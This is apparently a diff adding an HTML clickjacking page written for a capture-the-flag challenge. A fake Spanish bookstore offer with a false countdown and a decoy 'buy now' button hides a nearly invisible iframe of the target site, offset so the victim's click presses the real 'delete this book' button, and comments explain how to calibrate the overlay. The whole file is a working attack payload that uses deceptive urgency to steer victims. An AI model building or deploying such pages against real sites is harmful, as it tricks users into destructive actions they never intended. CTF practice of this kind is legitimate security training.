@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>📚 LibrosMania - ¡Ofertas Increíbles!</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body { font-family: Georgia, serif; background: #f5f0e8; overflow: hidden; }
+
+    /* ==============================
+       CAPA SEÑUELO (debajo, z-index bajo)
+    ============================== */
+    #sensuelo {
+      position: absolute;
+      top: 0; left: 0;
+      width: 100vw; height: 100vh;
+      z-index: 1;
+      background: linear-gradient(135deg, #1a1a2e 0%, #16213e 50%, #0f3460 100%);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-start;
+      padding-top: 40px;
+    }
+
+    .logo {
+      font-size: 2.5rem;
+      color: #e2c27d;
+      letter-spacing: 2px;
+      margin-bottom: 8px;
+    }
+
+    .subtitle {
+      color: #8899aa;
+      font-size: 0.9rem;
+      margin-bottom: 40px;
+    }
+
+    .offer-card {
+      background: linear-gradient(145deg, #1e2a4a, #243156);
+      border: 1px solid #e2c27d44;
+      border-radius: 16px;
+      padding: 36px 48px;
+      text-align: center;
+      max-width: 480px;
+      width: 90%;
+      box-shadow: 0 20px 60px rgba(0,0,0,0.5), 0 0 0 1px rgba(226,194,125,0.1);
+    }
+
+    .badge {
+      display: inline-block;
+      background: #e2c27d;
+      color: #1a1a2e;
+      font-size: 0.75rem;
+      font-weight: bold;
+      letter-spacing: 2px;
+      padding: 4px 12px;
+      border-radius: 20px;
+      margin-bottom: 20px;
+      text-transform: uppercase;
+    }
+
+    .offer-title {
+      color: #ffffff;
+      font-size: 1.6rem;
+      margin-bottom: 12px;
+      line-height: 1.3;
+    }
+
+    .offer-desc {
+      color: #8899aa;
+      font-size: 0.95rem;
+      margin-bottom: 28px;
+      line-height: 1.6;
+    }
+
+    .price-block {
+      margin-bottom: 28px;
+    }
+
+    .old-price {
+      color: #556677;
+      text-decoration: line-through;
+      font-size: 1.1rem;
+    }
+
+    .new-price {
+      color: #e2c27d;
+      font-size: 2.8rem;
+      font-weight: bold;
+    }
+
+    .countdown {
+      color: #ff6b6b;
+      font-size: 0.85rem;
+      margin-bottom: 24px;
+      letter-spacing: 1px;
+    }
+
+    /* EL BOTÓN SEÑUELO - este es el que el bot buscará con id="objetivo" */
+    #objetivo {
+      display: block;
+      width: 100%;
+      padding: 16px;
+      background: linear-gradient(135deg, #e2c27d, #c9a84c);
+      color: #1a1a2e;
+      font-size: 1.1rem;
+      font-weight: bold;
+      border: none;
+      border-radius: 10px;
+      cursor: pointer;
+      letter-spacing: 1px;
+      transition: transform 0.15s, box-shadow 0.15s;
+      position: relative; /* necesario para z-index */
+      z-index: 1;
+    }
+
+    #objetivo:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 8px 25px rgba(226, 194, 125, 0.4);
+    }
+
+    .trust-line {
+      color: #445566;
+      font-size: 0.78rem;
+      margin-top: 14px;
+    }
+
+    /* ==============================
+       IFRAME REAL (encima, invisible)
+       CRITICAL: z-index mayor que #objetivo
+    ============================== */
+    #iframe-ataque {
+      position: absolute;
+      /* 
+        Ajuste de offset: el botón "Borrar este libro" está aprox a 650px
+        desde el top en la página real. Queremos que quede sobre #objetivo.
+        #objetivo está aprox a 370px desde el top de nuestra página.
+        
+        Desplazamos el iframe hacia ARRIBA: top = -(650 - 370) = -280px
+        
+        Si no funciona, ajusta este valor en incrementos de 20px.
+        Usa la herramienta de debug abajo para calibrar.
+      */
+      top: -360px;
+      left: 0;
+      width: 900px;
+      height: 1200px;
+      
+      opacity: 0.00001; /* prácticamente invisible pero funcional */
+      z-index: 999;     /* MUY por encima del señuelo */
+      
+      pointer-events: all; /* que reciba los clicks */
+      border: none;
+    }
+
+  </style>
+</head>
+<body>
+
+  <!-- ===== CAPA SEÑUELO (z-index: 1) ===== -->
+  <div id="sensuelo">
+    <div class="logo">📚 LibrosMania</div>
+    <div class="subtitle">Tu librería de confianza desde 2024</div>
+
+    <div class="offer-card">
+      <span class="badge">🔥 Oferta Flash</span>
+      <h1 class="offer-title">Pack Clásicos de la Literatura</h1>
+      <p class="offer-desc">
+        Los 10 libros más vendidos del año en un pack exclusivo con envío gratis.
+        ¡Solo quedan 3 unidades!
+      </p>
+      <div class="price-block">
+        <div class="old-price">Antes: 89,99€</div>
+        <div class="new-price">44,99€</div>
+      </div>
+      <div class="countdown">⏰ Oferta termina en: 00:04:32</div>
+
+      <button id="objetivo">
+        🛒 ¡COMPRAR AHORA — 50% DESCUENTO!
+      </button>
+
+      <p class="trust-line">✓ Pago seguro &nbsp;·&nbsp; ✓ Devolución gratis &nbsp;·&nbsp; ✓ Envío en 24h</p>
+    </div>
+  </div>
+
+  <!-- ===== IFRAME REAL (z-index: 999, invisible) ===== -->
+  <iframe
+    id="iframe-ataque"
+    src="https://ctf.fap.hispasec.com:8018/books/1"
+    scrolling="no"
+    sandbox="allow-forms allow-scripts allow-same-origin"
+  ></iframe>
+
+  <!-- Contador falso para más urgencia -->
+  <script>
+    let seconds = 272;
+    const countdown = document.querySelector('.countdown');
+    setInterval(() => {
+      seconds = Math.max(0, seconds - 1);
+      const m = Math.floor(seconds / 60).toString().padStart(2, '0');
+      const s = (seconds % 60).toString().padStart(2, '0');
+      countdown.textContent = `⏰ Oferta termina en: 00:${m}:${s}`;
+    }, 1000);
+  </script>
+
+</body>
+</html>
